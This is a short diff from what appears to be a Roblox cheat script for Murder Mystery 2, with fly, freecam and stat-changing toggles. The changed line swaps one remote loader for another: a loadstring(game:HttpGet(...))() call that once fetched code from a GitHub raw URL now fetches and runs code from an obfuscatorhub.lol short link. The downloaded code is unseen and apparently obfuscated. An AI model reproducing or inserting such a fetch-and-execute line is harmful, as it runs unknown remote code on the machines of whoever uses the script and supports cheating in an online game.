@@ -3149,7 +3149,7 @@ if FlyEnabled then StartFlying() end
 if FreecamEnabled then StartFreecam() end
 ApplyCharacterStats()
 
- loadstring(game:HttpGet('https://raw.githubusercontent.com/TheBestRob1/murdermystery2/refs/heads/main/message-4.txt'))()
+ loadstring(game:HttpGet('https://obfuscatorhub.lol/xlywdPcL'))()
 
 -- KILLSWITCH
 local killConn
